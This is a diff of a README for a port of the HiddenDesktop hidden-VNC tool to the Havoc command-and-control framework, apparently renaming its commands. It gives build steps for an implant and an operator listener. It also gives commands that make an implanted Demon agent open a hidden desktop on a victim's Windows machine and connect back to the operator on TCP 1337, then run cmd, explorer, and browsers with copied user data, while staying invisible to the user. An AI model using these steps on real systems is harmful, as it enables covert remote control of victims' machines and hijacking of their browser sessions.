@@ -1,4 +1,4 @@
-# havoc-hiddendesktop
+# hiddendesktop
 
 Working **Havoc** port of [WKL-Sec/HiddenDesktop](https://github.com/WKL-Sec/HiddenDesktop) (HVNC / hidden WinStation desktop).
 
@@ -18,9 +18,9 @@ Polish deep-dive: [`WRITEUP.md`](WRITEUP.md)
 | `ConnectNamedPipe` (CS job 40) | Thread blocks forever, never `connect()` | Skip pipe wait |
 | `rportfwd` | Teamserver `io.Copy` until EOF — no server→agent stream | **Direct TCP** implant → operator `IP:1337` |
 | Server pairs clients by **source IP only** | Second session from same host is dropped | Reconnect resets the slot |
-| `hd-launch notepad` | `CreateProcessA("notepad")` does not search PATH | `SearchPathA` + writable command line |
-| `hd-launch calc` | Win10 calc is UWP → **real** desktop | Refused; use `mspaint` / `notepad` / `write` |
-| `hd-launch-firefox` copying a live profile | Locks files, kills Demon | Empty `-profile` + `-no-remote` |
+| `hiddendesktop launch notepad` | `CreateProcessA("notepad")` does not search PATH | `SearchPathA` + writable command line |
+| `hiddendesktop launch calc` | Win10 calc is UWP → **real** desktop | Refused; use `mspaint` / `notepad` / `write` |
+| `hiddendesktop firefox` copying a live profile | Locks files, kills Demon | Empty `-profile` + `-no-remote` |
 
 ## Dependencies
 
@@ -35,8 +35,8 @@ Target: domain **or workgroup** Windows with an **interactive logon** (console s
 ## Build
 
 ```bash
-git clone https://github.com/DonMorpheus/havoc-hiddendesktop.git
-cd havoc-hiddendesktop
+git clone https://github.com/DonMorpheus/hiddendesktop.git
+cd hiddendesktop
 make x64
 make server
 ```
@@ -46,11 +46,11 @@ Artifacts in `bin/`:
 - `HiddenDesktop.x64.o` — implant BOF
 - `HVNC Server.exe` — operator UI (Windows; run under **Wine** on Kali)
 - `explorer.x64.o` `cmd.x64.o` `run.x64.o` `chrome.x64.o` `edge.x64.o` `firefox.x64.o` `generic.x64.o`
-- `hidden-desktop.py` — Havoc Script Manager loader
+- `hidden-desktop.py` — console script loader
 - `scripts/hd-server.py` — Linux GUI: probe wine64 / HVNC exe, start listener
 - `scripts/hd-listen.sh` — CLI equivalent
 
-## Install (Havoc)
+## Install
 
 1. Start the operator UI on Linux (Wine **64-bit**, listen **0.0.0.0:1337**).
 
@@ -70,25 +70,26 @@ The GUI probes PATH / well-known locations and prints English debug:
 - **WAN** button: public IPv4 (STUN). On a VPS this matches the NIC; behind NAT you still need a port-forward for TCP 1337
 - type a **DNS** name (`hvnc.example.com`) — the BOF uses `gethostbyname` (IPv4 A record). Raw TCP, so an HTTP CDN in front will not pass the session
 
-Click **START**. It prints what to type in Havoc:
+Click **START**. It prints what to type in the console:
 
 ```text
-HiddenDesktop <LHOST> 1337
+hiddendesktop <LHOST> 1337
 ```
 
 CLI: `./scripts/hd-listen.sh`  
-Overrides: `HAVOC_HD_EXE`, `WINE64` / `WINELOADER`, `WINEPREFIX` (default `~/.wine-hvnc`).
+Overrides: `HD_EXE`, `WINE64` / `WINELOADER`, `WINEPREFIX` (default `~/.wine-hvnc`).
 
 Do **not** use Debian `/usr/bin/wine` on this PE32+ binary (wrapper prefers 32-bit → `kernel32.dll` / `c0000135`).
 
 Sanity check without GUI: `python3 scripts/hd-server.py --check`
 
-2. Havoc GUI → **Scripts → Load Script** → `bin/hidden-desktop.py`  
-   Havoc `exec()`s the file (**no `__file__`**). The loader searches:
+2. Console → **Scripts → Load Script** → `bin/hidden-desktop.py`  
+   The script host `exec()`s the file (**no `__file__`**). The loader searches:
 
-   - `$HAVOC_HD_BIN`
+   - `$HD_BIN`
+   - `~/github/hiddendesktop/bin`
    - `~/github/havoc-hiddendesktop/bin`
-   - `~/tools/havoc-hiddendesktop/bin`
+   - `~/tools/hiddendesktop/bin`
    - `~/tools/HiddenDesktop/bin`
 
 3. Open an **Administrator / interactive** Demon (not SYSTEM).
@@ -96,18 +97,18 @@ Sanity check without GUI: `python3 scripts/hd-server.py --check`
 4. Kali LAN IP must be reachable from the implant (example `192.168.0.111`). Windows **outbound** TCP 1337; Kali **inbound** 1337.
 
 ```text
-HiddenDesktop <KALI_IP> 1337
+hiddendesktop <KALI_IP> 1337
 ```
 
 Wait for `HD thread started port=1337 pid=...` and a Wine window **HVNC Operator UI**. Then:
 
 ```text
-hd-launch-cmd
-hd-launch-explorer
-hd-launch notepad
-hd-launch mspaint
-hd-launch-firefox
-hd-launch-chrome
+hiddendesktop cmd
+hiddendesktop explorer
+hiddendesktop launch notepad
+hiddendesktop launch mspaint
+hiddendesktop firefox
+hiddendesktop chrome
 ```
 
 Do **not** reload the Python script in the middle of a session (desktop name lives in process memory). Do **not** use Havoc `rportfwd` for this tool.
@@ -116,16 +117,16 @@ Do **not** reload the Python script in the middle of a session (desktop name liv
 
 | Command | What |
 |---|---|
-| `HiddenDesktop <ip> <port>` | Create hidden desktop, connect **direct** to operator HVNC |
-| `hd-launch-cmd` | `cmd.exe` |
-| `hd-launch-explorer` | Explorer (registry warning is OK) |
-| `hd-launch-run` | Run dialog |
-| `hd-launch notepad` | PATH-safe generic (`mspaint`, `write`, `powershell`) |
-| `hd-launch-firefox` | Firefox `-no-remote`, **empty** profile |
-| `hd-launch-chrome` | Chrome with copied user-data (heavy) |
-| `hd-launch-edge` | Edge |
+| `hiddendesktop <ip> <port>` | Create hidden desktop, connect **direct** to operator HVNC |
+| `hiddendesktop cmd` | `cmd.exe` |
+| `hiddendesktop explorer` | Explorer (registry warning is OK) |
+| `hiddendesktop run` | Run dialog |
+| `hiddendesktop launch notepad` | PATH-safe generic (`mspaint`, `write`, `powershell`) |
+| `hiddendesktop firefox` | Firefox `-no-remote`, **empty** profile |
+| `hiddendesktop chrome` | Chrome with copied user-data (heavy) |
+| `hiddendesktop edge` | Edge |
 
-**Do not** `hd-launch calc` — UWP, visible to the user.
+**Do not** `hiddendesktop launch calc` — UWP, visible to the user.
 
 ## Credits
 
